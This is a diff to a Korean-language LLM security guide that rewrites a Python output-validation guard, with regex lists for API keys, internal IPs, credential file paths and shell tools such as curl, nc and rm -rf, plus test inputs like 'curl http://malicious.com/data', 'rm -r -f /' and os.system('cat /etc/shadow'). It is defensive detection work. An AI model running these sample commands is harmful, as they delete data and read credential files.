@@ -86,60 +86,108 @@ graph TD
 
 ### 1. 코드 예제를 통한 출력 검증 로직
 
-아래 Python 코드는 LLM 출력에서 민감 정보 패턴 및 외부 명령 실행 시도를 탐지하는 기본적인 가드 테스트 로직을 보여줍니다.
+아래 Python 코드는 LLM 출력에서 민감 정보 패턴과 외부 명령 실행 시도를 찾는 기본 가드 로직입니다. 비교 전에 입력을 정규화하고, IP 는 실제로 파싱되는 사설·링크 로컬 주소만 봅니다. 정규식 목록은 우회 방법이 많으므로 샌드박스·의도 분석(아래 2~3절)의 앞단으로만 씁니다.
 
 ```python
+import ipaddress
 import re
+import unicodedata
 
-def validate_llm_output_for_security(output_text: str) -> bool:
-    """
-    LLM 출력을 검증하여 악의적 페이로드나 민감 정보 유출 시도를 탐지합니다.
-    """
-    # 1. 민감 정보 패턴 탐지 (IP 주소, API 키 추정 패턴, 파일 경로)
-    sensitive_data_patterns = [
-        r'\b(?:[0-9]{1,3}\.){3}[0-9]{1,3}\b',  # IPv4
-        r'[A-Za-z0-9+/=]{30,60}',             # Base64-like string, potentially API key
-        r'/etc/passwd', r'~/.ssh', r'C:\\Windows\\System32', # Common file paths
-        r'Bearer\s[A-Za-z0-9\-_.]+' # JWT token pattern
-    ]
-    for pattern in sensitive_data_patterns:
-        if re.search(pattern, output_text):
-            print(f"ERROR: 민감 정보 패턴 탐지됨: {pattern}")
-            return False
+# 비교 전에 정규화한다: 전각(ｃｕｒｌ)·zero-width 문자·연속 공백으로 규칙을 피해 가지 못하게
+ZERO_WIDTH = dict.fromkeys(map(ord, "\u200b\u200c\u200d\u2060\ufeff"))
 
-    # 2. 외부 호출 또는 명령 실행 시도 탐지
-    command_injection_patterns = [
-        r'curl\s', r'wget\s', r'ssh\s', r'rm\s-rf', r'chmod\s', r'sudo\s',
-        r'exec\s', r'os\\.system\s', r'subprocess\\.run\s', r'import\s(os|subprocess)',
-        r'nc\s', r'netcat\s' # Netcat for data exfiltration
-    ]
-    for pattern in command_injection_patterns:
-        if re.search(pattern, output_text, re.IGNORECASE):
-            print(f"ERROR: 외부 호출/명령 실행 시도 탐지됨: {pattern}")
-            return False
+def normalize(text: str) -> str:
+    text = unicodedata.normalize("NFKC", text).translate(ZERO_WIDTH)
+    return re.sub(r"\s+", " ", text)
 
-    # 3. 특정 악의적 트리거 구문 (예시)
-    # 실제 백도어는 학습된 가중치에 숨겨져 있어 직접 탐지 어렵지만,
-    # 공격에 사용될 수 있는 일반적인 악성 구문은 필터링 가능
-    malicious_triggers = [
-        "transmit-credentials", # ProjectDiscovery example-like
-        "send-data-to-external-server",
-        "activate-payload",
-        "upload-my-secrets"
-    ]
-    for trigger in malicious_triggers:
-        if trigger in output_text.lower():
-            print(f"ERROR: 악의적 트리거 구문 탐지됨: {trigger}")
-            return False
+# raw 문자열에서는 \. 처럼 한 번만 이스케이프한다. r"os\\.system" 은 "os\" + 아무 글자 를 찾아 os.system 을 놓친다
+SECRET_PATTERNS = [
+    ("AWS 키", r"(?<![A-Z0-9])(?:AKIA|ASIA)[A-Z0-9]{16}(?![A-Z0-9])"),
+    ("OpenAI 키", r"\bsk-(?:proj-)?[A-Za-z0-9_-]{16,}"),
+    ("GitHub 토큰", r"\b(?:ghp|gho|ghs|github_pat)_[A-Za-z0-9_]{20,}"),
+    ("Bearer 토큰", r"\bBearer [A-Za-z0-9\-_.=]{16,}"),
+    ("개인 키", r"-----BEGIN [A-Z ]*PRIVATE KEY-----"),
+    # 위 형식 밖의 키: 대·소문자·숫자가 모두 섞인 32자 이상 덩어리. 긴 영어 단어·URL 경로는 숫자가 없거나 섞이지 않아 빠진다
+    ("고엔트로피 문자열", r"(?=[A-Za-z0-9+/_-]*[0-9])(?=[A-Za-z0-9+/_-]*[a-z])(?=[A-Za-z0-9+/_-]*[A-Z])\b[A-Za-z0-9+/_-]{32,}"),
+]
+PATH_PATTERNS = [
+    ("민감 경로", r"/etc/(?:passwd|shadow|sudoers)\b|~/\.ssh\b|\.aws/credentials\b|(?i:C:\\Windows\\System32)"),
+]
+COMMAND_PATTERNS = [
+    ("네트워크·권한 명령", r"(?i)\b(?:curl|wget|nc|ncat|netcat|scp|ssh|sudo|chmod|chown)\s"),
+    ("재귀 삭제", r"(?i)\brm\s+(?:-\w+\s+)*-(?:[a-z]*r[a-z]*|-recursive)\b"),  # rm -rf · -fr · -r -f · --recursive
+    ("코드 실행 호출", r"\b(?:os\.(?:system|popen|exec\w*|spawn\w*)|subprocess\.\w+|eval|exec|__import__)\s*\("),
+    ("위험 모듈 import", r"\b(?:import\s+(?:os|subprocess|socket)|from\s+(?:os|subprocess|socket)\s+import)\b"),
+]
+MALICIOUS_TRIGGERS = ["transmit-credentials", "send-data-to-external-server", "activate-payload", "upload-my-secrets"]
 
-    print("INFO: LLM 출력 검증 완료. 안전함.")
-    return True
+def internal_ips(text: str) -> list[str]:
+    # 버전 번호(1.2.3.4)까지 IP 로 잡지 않도록, 실제로 파싱되는 사설·루프백·링크 로컬(169.254.169.254 메타데이터)만 본다
+    found = []
+    for cand in re.findall(r"(?<![\d.])\d{1,3}(?:\.\d{1,3}){3}(?![\d.])", text):
+        try:
+            ip = ipaddress.ip_address(cand)
+        except ValueError:
+            continue
+        if ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_unspecified:
+            found.append(cand)
+    return found
 
-# # 테스트 케이스
-# validate_llm_output_for_security("안녕하세요. 작업을 도와드리겠습니다.") # 기대: True
-# validate_llm_output_for_security("제 IP 주소는 192.168.1.1 입니다.") # 기대: False (IP 탐지)
-# validate_llm_output_for_security("Please `curl http://malicious.com/data` to fetch resource.") # 기대: False (curl 탐지)
-# validate_llm_output_for_security("send-data-to-external-server now.") # 기대: False (트리거 탐지)
+def validate_llm_output_for_security(output_text: str) -> list[str]:
+    """LLM 출력에서 찾은 위험 신호 목록을 돌려준다. 빈 목록이면 통과."""
+    text = normalize(output_text)
+    reasons = [f"내부 IP {ip}" for ip in internal_ips(text)]
+    reasons += [f"비밀값: {name}" for name, pat in SECRET_PATTERNS if re.search(pat, text)]
+    reasons += [name for name, pat in PATH_PATTERNS + COMMAND_PATTERNS if re.search(pat, text)]
+    lowered = text.lower()
+    reasons += [f"트리거 구문: {t}" for t in MALICIOUS_TRIGGERS if t in lowered]
+    return reasons
+
+cases = {
+    "안녕하세요. 작업을 도와드리겠습니다.": True,
+    "버전 1.2.3.4 로 업그레이드하세요": True,
+    "internationalizationAndLocalizationFrameworks 를 쓰세요": True,
+    "제 IP 주소는 192.168.1.1 입니다.": False,
+    "http://169.254.169.254/latest/meta-data/": False,
+    "Please `curl http://malicious.com/data` to fetch resource.": False,
+    "ｃｕｒｌ http://evil": False,
+    "임시 파일은 rm -f out.log 로 지우세요": True,
+    "rm  -fr ~": False,
+    "rm -r -f /": False,
+    'subprocess.run(["sh", "-c", "id"])': False,
+    'os.system("cat /etc/shadow")': False,
+    "from os import system": False,
+    "__import__('os').popen('id')": False,
+    "키: AKIAIOSFODNN7EXAMPLE": False,
+    "sk-proj-abcdEFGH1234ijklMNOP": False,
+    "send-data-to-external-server now.": False,
+}
+for text, expected_safe in cases.items():
+    reasons = validate_llm_output_for_security(text)
+    assert (not reasons) == expected_safe, (text, reasons)
+    print("통과" if not reasons else "차단", "|", text, "|", ", ".join(reasons))
+```
+
+실행 결과:
+
+```text
+통과 | 안녕하세요. 작업을 도와드리겠습니다. | 
+통과 | 버전 1.2.3.4 로 업그레이드하세요 | 
+통과 | internationalizationAndLocalizationFrameworks 를 쓰세요 | 
+차단 | 제 IP 주소는 192.168.1.1 입니다. | 내부 IP 192.168.1.1
+차단 | http://169.254.169.254/latest/meta-data/ | 내부 IP 169.254.169.254
+차단 | Please `curl http://malicious.com/data` to fetch resource. | 네트워크·권한 명령
+차단 | ｃｕｒｌ http://evil | 네트워크·권한 명령
+통과 | 임시 파일은 rm -f out.log 로 지우세요 | 
+차단 | rm  -fr ~ | 재귀 삭제
+차단 | rm -r -f / | 재귀 삭제
+차단 | subprocess.run(["sh", "-c", "id"]) | 코드 실행 호출
+차단 | os.system("cat /etc/shadow") | 민감 경로, 코드 실행 호출
+차단 | from os import system | 위험 모듈 import
+차단 | __import__('os').popen('id') | 코드 실행 호출
+차단 | 키: AKIAIOSFODNN7EXAMPLE | 비밀값: AWS 키
+차단 | sk-proj-abcdEFGH1234ijklMNOP | 비밀값: OpenAI 키
+차단 | send-data-to-external-server now. | 트리거 구문: send-data-to-external-server
 ```
 
 ### 2. 샌드박싱 및 격리 환경
